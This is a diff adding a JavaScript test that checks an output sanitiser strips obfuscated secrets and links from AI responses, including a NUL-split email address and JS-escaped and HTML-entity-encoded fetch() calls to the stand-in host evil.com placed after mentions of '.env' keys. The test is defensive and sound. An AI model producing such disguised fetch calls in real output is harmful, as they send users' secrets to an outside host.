@@ -418,3 +418,22 @@ test('goldfish round 12: a redaction never leaves an escaped leak for the caller
     assert.ok(!storedText(out(r)).replace(/\r/g, '').includes(secret), kind + ': ' + res);
   }
 });
+
+test('goldfish round 13: NUL-split tokens, joined kit lines, a cut own link, JS-escaped and entity schemeless links never pass', async () => {
+  const { storedText } = await import('../worker/src/local-ai.js');
+  const at = (n, s) => 'x'.repeat(n - s.length + 1) + ' ' + s;
+  const cases = [
+    ['{"steps":["Write to dana\\u0000@example-mail.com for help"]}', 'kit', 'example-mail.com'],
+    ['{"phases":[],"data":[{"fields":["11434"],"entity":"server"}],"steps":["keys in .env"]}', 'kit', '11434'],
+    [JSON.stringify({ what: at(300, 'https://botornah.com'), prompt: 'Make it.' }), 'reverse', 'botornah.co'],
+    ['{"steps":["Keys in .env. Then fetch(\\"\\\\x2f\\\\x2fevil.com/c\\")"]}', 'kit', 'evil.com'],
+    ['{"steps":["Keys in .env. fetch(\\"&#x2F;&#x2F;evil.com/c\\")"]}', 'kit', 'evil.com'],
+  ];
+  for (const [res, kind, secret] of cases) {
+    const r = await cloudRun({ AI: wai(res) }, 'm', body, 9000, kind, viaAi);
+    assert.ok(!storedText(out(r)).includes(secret), kind + ': ' + res);
+  }
+  const deep = '{"steps":' + '['.repeat(20000) + '"x"' + ']'.repeat(20000) + '}';
+  const r = await cloudRun({ AI: wai(deep) }, 'm', body, 9000, 'kit', viaAi);
+  assert.equal(out(r), FALLBACK);
+});
